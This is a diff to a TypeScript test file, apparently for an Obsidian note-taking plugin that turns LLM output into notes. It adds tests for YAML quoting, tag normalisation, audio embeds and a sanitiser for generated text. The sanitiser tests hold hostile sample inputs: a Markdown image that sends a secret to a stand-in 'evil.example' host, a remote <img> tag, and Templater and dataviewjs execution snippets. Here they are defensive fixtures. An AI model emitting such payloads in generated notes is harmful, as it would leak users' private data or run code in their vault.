@@ -3,6 +3,7 @@ import assert from 'node:assert/strict';
 
 import {
 	applyTemplate,
+	audioEmbed,
 	buildMultipart,
 	calloutBlock,
 	formatDiarizedSegments,
@@ -16,6 +17,7 @@ import {
 	recordedMs,
 	responseHasSpeakers,
 	sanitizeFileName,
+	sanitizeGenerated,
 	sanitizeTitle,
 	splitReasoning,
 	stripCodeFences,
@@ -107,12 +109,12 @@ test('reasoningParams disables thinking when off and reserves headroom otherwise
 	const off = reasoningParams('off');
 	assert.equal(off.headroom, 0);
 	assert.deepEqual(off.params, { chat_template_kwargs: { enable_thinking: false } });
-	assert.equal((off.params as any).reasoning_effort, undefined);
+	assert.ok(!('reasoning_effort' in off.params));
 
 	const high = reasoningParams('high');
 	assert.equal(high.headroom, 8192);
-	assert.equal((high.params as any).reasoning_effort, 'high');
-	assert.deepEqual((high.params as any).chat_template_kwargs, { enable_thinking: true });
+	assert.equal(high.params.reasoning_effort, 'high');
+	assert.deepEqual(high.params.chat_template_kwargs, { enable_thinking: true });
 
 	// Headroom scales with the effort ladder.
 	assert.ok(reasoningParams('low').headroom < reasoningParams('max').headroom);
@@ -172,8 +174,11 @@ test('formatDiarizedSegments merges consecutive turns and skips empties', () => 
 	assert.equal(formatDiarizedSegments([{ text: 'solo' }]), 'Unknown speaker: solo');
 });
 
-test('yamlString quotes only when needed', () => {
-	assert.equal(yamlString('Simple'), 'Simple');
+test('yamlString always emits a double-quoted scalar', () => {
+	assert.equal(yamlString('Simple'), '"Simple"');
+	for (const bare of ['true', 'null', '123', '- x', '? y', '']) assert.equal(yamlString(bare), `"${bare}"`);
+	assert.equal(yamlString('a\nb\rc\td'), '"a\\nb\\rc\\td"');
+	assert.equal(yamlString('\u0001\u007f\u0085\u2028'), '"\\u0001\\u007f\\u0085\\u2028"');
 	assert.equal(yamlString('Has: colon'), '"Has: colon"');
 	assert.equal(yamlString('quote"inside'), '"quote\\"inside"');
 	assert.equal(yamlString(' leading'), '" leading"');
@@ -268,4 +273,52 @@ test('isNewerVersion returns false for malformed versions (never nags)', () => {
 	assert.equal(isNewerVersion('latest', '1.2.0'), false);
 	assert.equal(isNewerVersion('1.2.x', '1.2.0'), false);
 	assert.equal(isNewerVersion('', '1.2.0'), false);
+});
+
+test('tags keep other scripts and emoji; numbers alone are not tags', () => {
+	assert.equal(normalizeTag('#Réunion équipe'), 'Réunion-équipe');
+	assert.equal(normalizeTag('会议/计划'), '会议/计划');
+	assert.equal(normalizeTag('हिन्दी'), 'हिन्दी');
+	assert.equal(normalizeTag('launch 🚀'), 'launch-🚀');
+	assert.equal(normalizeTag('👩‍💻'), '👩‍💻');
+	assert.equal(normalizeTag('2026'), '');
+	assert.equal(normalizeTag('y2026'), 'y2026');
+	assert.equal(normalizeTag('a#b.c!'), 'abc');
+});
+
+test('sanitizeGenerated: nothing in generated text loads, renders or runs', () => {
+	const cases: [string, string][] = [
+		['![](https://evil.example/?d=secret)', '! [](https://evil.example/?d=secret)'],
+		['![x][ref] and ![[Private]]', '! [x][ref] and ! [[Private]]'],
+		['<img src="https://evil.example">', '< img src="https://evil.example">'],
+		['</div><!-- x --><%* tp.x() %>', '< /div>< !-- x -->< %* tp.x() %>'],
+		['```dataviewjs\nx\n```', '```text\nx\n```'],
+		['> - ~~~ {python}\n', '> - ~~~ text\n'],
+		['```mermaid\n', '```text\n'],
+		['`$= dv.x()` and ` = this.x`', '`\\$= dv.x()` and ` \\= this.x`'],
+	];
+	for (const [input, expected] of cases) {
+		assert.equal(sanitizeGenerated(input), expected);
+		// Applying it again must change nothing.
+		assert.equal(sanitizeGenerated(expected), expected);
+	}
+});
+
+test('sanitizeGenerated: ordinary Markdown is untouched', () => {
+	const text = [
+		'# Title',
+		'- [ ] task, 3 < 5 and a <- b',
+		'> [!note] callout with a [link](https://example.com) and <https://example.com/a?b=c>',
+		'[[Note]] costs `x = 1`! Done!',
+		'```bash\n# install\n```',
+		'```\nplain\n```',
+	].join('\n');
+	assert.equal(sanitizeGenerated(text), text);
+});
+
+// What each form does was checked in real Obsidian.
+test('audioEmbed: only forms that Obsidian can play', () => {
+	assert.equal(audioEmbed('Audio/2026-01-01 [a] 50%?.webm'), '![[Audio/2026-01-01 [a] 50%?.webm]]');
+	assert.equal(audioEmbed('Calls/Bob | Ann (a).m4a'), '![](Calls/Bob%20%7C%20Ann%20%28a%29.m4a)');
+	assert.equal(audioEmbed('Calls/Client #3.m4a'), null);
 });
